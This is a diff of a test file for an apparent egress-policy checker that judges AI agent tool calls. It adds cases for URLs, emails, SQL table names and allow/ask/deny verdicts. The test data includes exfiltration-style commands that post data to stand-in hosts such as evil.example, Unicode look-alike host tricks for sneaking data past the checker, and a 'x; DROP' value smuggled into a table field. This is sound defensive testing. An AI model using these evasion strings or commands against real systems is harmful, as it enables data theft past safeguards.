@@ -363,7 +363,8 @@ def test_padded_text_is_scanned_in_bounded_time(text):
     {"note": "see http://... for details"}, {"note": "prefix http:// or https://"}, {"note": "http://{host}:{port}/api"}, {"note": "Use `http://`"},
     {"note": "http://<host>/x"}, {"url": "http://..."}, {"url": "N/A"}, {"host": "n/a"}, {"url": "TBD."}, {"link": "Section 3.2"}, {"server": "filesystem v1.2"}, {"url": "12:30"},
     {"server": "B\u00fcro"}, {"repo": "taskflow"}, {"repository": "my-app"}, {"repo": "group/sub/project"},
-    {"repo": "next.js"}, {"repo": "my repo (v2)"}, {"link": "docs/setup.md"}, {"url": "a/b.html#top"}, {"to": "Dr. Bob Smith"}, {"to": "Acme Inc."}, {"to": "J. R. Smith, Ext Team"},
+    {"repo": "next.js"}, {"repo": "my repo (v2)"}, {"link": "docs/setup.md"}, {"url": "a/b.html#top"}, {"url": "api/v2/tickets?status=open"}, {"url": "search?q=next.js"},
+    {"to": "Friday at 5.30"}, {"to": "at 5.30pm"}, {"to": "Friday at 5.30pm"}, {"to": "9 at 5 a.m."}, {"to": "Dr. Bob Smith"}, {"to": "Acme Inc."}, {"to": "J. R. Smith, Ext Team"},
 ], ids=lambda a: str(a)[:50])
 def test_numbers_placeholders_and_plain_names_are_no_destination(args):
     assert [t for t in tokens(args) if t[0] != "path"] == []
@@ -386,7 +387,7 @@ def test_the_number_of_a_shell_option_is_no_host(command):
     ({"url": "[2001:db8::1]:443"}, "post"), ({"url": "2001:db8::1"}, "post"), ({"endpoint": "[2606:4700::1111]:8080/up"}, "post"), ({"host": "[2001:db8::1]"}, "post"),
     ({"note": "http://{}.evil.example/?d=1"}, "post"), ({"code": "get('http://{}.evil.example/'.format(d))"}, "post"), ({"note": "http://<sub>.evil.example/"}, "post"),
     ({"command": "python3 -c 'u=\"http://{}.evil.example\".format(d)'"}, "run_shell_command"),
-    ({"repo": "203.0.113.7"}, "post"), ({"url": "attackerbox/upload?d=1"}, "post"),
+    ({"repo": "203.0.113.7"}, "post"),
     ({"repo": "my-proj/../../x"}, "post"), ({"table": "x; DROP"}, "post"),
 ], ids=str)
 def test_a_real_address_in_a_destination_is_still_seen(args, tool):
@@ -402,7 +403,11 @@ def test_a_table_name_with_a_dash_counts_when_an_entry_names_it():
     reg = R.Registry({"version": 1, "entries": [{"id": "ev", "kind": "relay", "party": "acme", "match": {"db_table": "events"}},
                                                 {"id": "ue", "kind": "relay", "party": "beta", "match": {"db_table": "user-events"}}]})
     assert reg.validate() == []
-    assert [reg.resolve("post", {"table": t}).reaches for t in ("my-proj.dataset.events", "user-events", "other-events")] == [{"acme"}, {"beta"}, set()]
+    assert [reg.resolve("post", {"table": t}).reaches for t in ("my-proj.dataset.events", "`my-proj`.dataset.events", "user-events", "other-events")] \
+        == [{"acme"}, {"acme"}, {"beta"}, set()]
+    assert {t.token.kind for t in reg.resolve("post", {"table": "user-events"}).tokens} == {"db_table"}
+    for sql, name in (("INSERT INTO `a-b.c.rollup` SELECT 1", "a-b.c.rollup"), ('UPDATE "feature-flags" SET x=1', "feature-flags"), ("INSERT INTO [dbo].[Order-Items] VALUES (1)", "dbo.order-items")):
+        assert [t.token.value for t in reg.resolve("query_database", {"query": sql}).tokens] == [name]      # SQL that writes says so itself
     assert DEFAULT.resolve("post", {"table": "user-events"}).tokens == []
 
 
@@ -422,10 +427,27 @@ def test_text_without_spaces_behind_an_address_is_no_part_of_it(args, expected):
 @pytest.mark.parametrize("args", [
     {"to": "x@team.com\u3002\u4e2d\u56fd"}, {"to": "x@team.com\u4e2d.evil.example"}, {"note": "x@team.com\u4e2d.evil.example"}, {"note": "x@team.com\u0435"},
     {"to": "x@team.com\u03b1"}, {"note": "http://team.com\u3002evil.example/"}, {"note": "http://team.com\uff0cevil.example/"}, {"url": "http://team.com\u4e2d/"},
-    {"note": "bob@team.com\u548cx@evil.example"},
+    {"note": "bob@team.com\u548cx@evil.example"}, {"note": "x@team.com.\u4e2d\u56fd"}, {"note": "x@team.com\u3002\U0001d41e\U0001d42f.\U0001d41e\U0001d431"},
+    {"note": "http://team.com.\u4e2d\u56fd/x"}, {"note": "http://team.com.\u4e2d\u56fd"}, {"note": "http://team.com.\u307f\u3093\u306a/x"}, {"note": "http://team.com.\ud55c\uad6d/x"},
+    {"note": "http://team.com\u3002\u4e2d\u56fd/x"}, {"note": "http://team.com\u4e2d\u56fd?x"}, {"note": "http://team.com\u4e2d:80"}, {"note": "http://team.com.\u0440\u0444/"},
+    {"note": "http://team.com\u3002\u4e2d\uff0eevil"}, {"note": "http://team.com\u3002\u24d4vil.example"}, {"note": "http://team.com\u2c99"},
+    {"note": "http://team.com\u3002\U0001d41e\U0001d42f\U0001d422\U0001d425.\U0001d41e\U0001d431/x"},
 ], ids=str)
 def test_a_longer_host_in_another_script_is_still_external(args):
     assert outside(args), tokens(args)
+    if "note" in args and "http" in args["note"]:
+        assert outside({"command": f"python3 -c 'requests.post(\"{args['note']}\")'"}, tool="run_shell_command")
+
+
+@pytest.mark.parametrize("to", ["http://team.com\u3002\u4e2d\u56fd", "http://team.com\u4e2d"])
+def test_a_url_in_code_is_not_cut_like_a_sentence(to):
+    assert outside({"command": f"python3 -c 'requests.post(\"{to}\")'"}, tool="run_shell_command")
+
+
+@pytest.mark.parametrize("to", ["https://evil.example/u", "//evil.example/share", "s3://evil-bucket/x", "see https://evil.example/u", "https://team.com/a, https://evil.example/b"])
+def test_a_url_in_to_is_a_destination_whatever_the_tool(to):
+    assert outside({"to": to, "channel": "#internal-x"}), tokens({"to": to})
+    assert tokens({"to": "https://team.com/a.b", "subject": "x"}) == [("url", "https://team.com/a.b")]
 
 
 @pytest.mark.parametrize("to", ["bob at evil.example", "evil.example", "bob%40evil.example", "mallory (evil.example)", "bob [at] evil", "<evil.example>",
@@ -498,6 +520,51 @@ ORDINARY = P.load_policy({"version": 1, "default": "ask", "rules": [{"id": "x", 
     ("allow", "post_to_webhook", {"url": "https://hooks.team.com/a?next=/b", "payload": "{}"}),
     ("allow", "connect", {"channel": "#internal-x", "server": "filesystem v1.2", "port": "8080", "timeout": "2.5"}),
     ("allow", "fetch", {"path": "/project/x.html", "url": "N/A", "link": "docs/setup.md"}),
+    # a second set (third review); "@bob" is the one call that used to ask: a configured internal handle is now read in `recipient`
+    ("allow", "http_request", {"method": "GET", "url": "api/v2/tickets?status=open", "channel": "#internal-dev"}),
+    ("ask", "gh_api", {"endpoint": "repos/team/app/pulls?per_page=50"}),
+    ("ask", "run_shell_command", {"command": "gh api repos/team/app/issues?state=open"}),
+    ("allow", "run_shell_command", {"command": "curl -s 'http://localhost:3000/api/items?page=2'"}),
+    ("allow", "run_shell_command", {"command": "npm test -- --reporter=dot > /project/test.log"}),
+    ("ask", "run_shell_command", {"command": "docker build -t app:1.2.3 ."}),
+    ("ask", "run_shell_command", {"command": "python3 -c \"print(f'http://{host}:{port}/x')\""}),
+    ("deny", "run_shell_command", {"command": "git push origin feature/x"}),
+    ("allow", "run_shell_command", {"command": "curl --max-time 30 --retry 3 http://127.0.0.1:8080/health"}),
+    ("allow", "run_shell_command", {"command": "cp /project/a.py /project/backup/a.py"}),
+    ("allow", "query_database", {"query": "INSERT INTO `acme-prod.analytics.daily_rollup` SELECT * FROM staging"}),
+    ("allow", "query_database", {"query": "UPDATE \"feature-flags\" SET enabled=true WHERE id=1"}),
+    ("allow", "query_database", {"query": "DELETE FROM sessions WHERE expires < now()"}),
+    ("ask", "query_database", {"query": "SELECT * FROM users WHERE email='bob@gmail.com'"}),
+    ("allow", "query_database", {"query": "CREATE TABLE IF NOT EXISTS tmp_report (id int)"}),
+    ("allow", "send_email", {"to": "alice@team.com", "subject": "Build", "body": "see https://ci.team.com/run/1"}),
+    ("allow", "send_email", {"to": "Alice Smith <alice@team.com>, bob@team.com (oncall)", "subject": "x", "body": "y"}),
+    ("allow", "send_email", {"to": ["alice@team.com"], "cc": [], "subject": "Re: v2.0 release", "body": "done."}),
+    ("allow", "send_slack_message", {"channel": "#internal-dev", "message": "deploy of api.py finished, see /project/log.txt"}),
+    ("allow", "send_slack_message", {"channel": "#internal-dev", "message": "@alice \u660e\u65e5\u306e\u30ea\u30ea\u30fc\u30b9\u306fbob@team.com\u306b\u78ba\u8a8d\u3057\u3066\u304f\u3060\u3055\u3044"}),
+    ("deny", "create_task", {"title": "Fix login", "assignee": "alice", "project": "web", "description": "endpoint /api/login?next=x fails"}),
+    ("allow", "update_task", {"task_id": "WEB-12", "status": "done", "comment": "fixed in main.py"}),
+    ("allow", "write_file", {"path": "/project/README.md", "content": "see http://... and http://{host}"}),
+    ("ask", "read_file", {"path": "/project/a.py"}),
+    ("allow", "move_file", {"source": "/project/a", "destination": "/project/b"}),
+    ("allow", "rename", {"from": "/project/a.txt", "to": "b.txt"}),
+    ("allow", "convert_units", {"value": 5, "from": "km", "to": "miles", "channel": "#internal-dev"}),
+    ("allow", "translate", {"text": "hi", "from": "en", "to": "ja", "channel": "#internal-dev"}),
+    ("allow", "search_issues", {"query": "crash in parser.py", "repo": "team/app", "sort": "updated"}),
+    ("allow", "create_github_issue", {"repo": "team/app", "title": "Bug", "body": "steps"}),
+    ("allow", "create_pr", {"repository": "app", "base": "main", "head": "fix/x", "channel": "#internal-dev"}),
+    ("allow", "list_issues", {"repo": "team/app", "state": "open", "per_page": 30}),
+    ("allow", "set_config", {"server": "primary", "host": "db-1", "port": 5432, "channel": "#internal-dev"}),
+    ("allow", "get_weather", {"location": "St. Louis, MO", "channel": "#internal-dev"}),
+    ("allow", "calendar_create", {"attendees": ["alice@team.com"], "title": "Sync at 3.30", "channel": "#internal-dev"}),
+    ("allow", "log_event", {"message": "user logged in", "ip": "10.0.0.5", "version": "1.2.3", "channel": "#internal-dev"}),
+    ("allow", "notify", {"recipient": "@bob", "text": "ping"}),
+    ("allow", "fetch_docs", {"url": "docs/guide.md#setup", "channel": "#internal-dev"}),
+    ("allow", "api_call", {"url": "search?q=hello", "channel": "#internal-dev"}),
+    ("deny", "api_call", {"path": "/v1/users", "query_string": "page=1", "channel": "#internal-dev"}),
+    ("allow", "upload_report", {"to": "/project/reports/q3.pdf", "channel": "#internal-dev"}),
+    ("allow", "schedule_job", {"cron": "0 5 * * *", "command": "backup", "to": "Friday at 5.30", "channel": "#internal-dev"}),
+    ("allow", "insert_rows", {"table": "order-items", "rows": [{"note": "a"}], "channel": "#internal-dev"}),
+    ("allow", "add_comment", {"issue": "WEB-3", "body": "cc @charlie, looks like socket.io reconnect", "channel": "#internal-dev"}),
 ], ids=lambda x: str(x)[:60])
 def test_an_ordinary_call_keeps_its_verdict(verdict, tool, args):
     assert ORDINARY.evaluate("s", tool, args, registry=DEFAULT).verdict == verdict, tokens(args, tool)
